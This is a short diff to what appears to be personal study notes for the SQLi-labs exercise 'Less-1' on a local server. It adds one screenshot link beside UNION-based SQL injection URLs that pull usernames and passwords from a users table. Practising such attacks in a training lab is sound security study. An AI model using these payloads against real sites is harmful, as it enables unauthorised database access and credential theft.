@@ -10,6 +10,7 @@
 6. http://127.0.0.1:8090/Less-1?id=-1%27%20union%20all%20select%201,2,GROUP_CONCAT(username)%20FROM%20users%20--+
 ![{BA0E4791-1758-48DC-AF79-87A26473C432}](https://github.com/user-attachments/assets/0d19be8e-eded-404e-a9ff-5161fe690f1b)
 http://127.0.0.1:8090/Less-1?id=-1%27%20union%20all%20select%201,2,GROUP_CONCAT(password)%20FROM%20users%20--+
+![{44B33B3A-F1E2-4B88-8DDD-F66D9B406459}](https://github.com/user-attachments/assets/a5294296-f36d-478d-81df-37966ad2c25e)
 
 
 
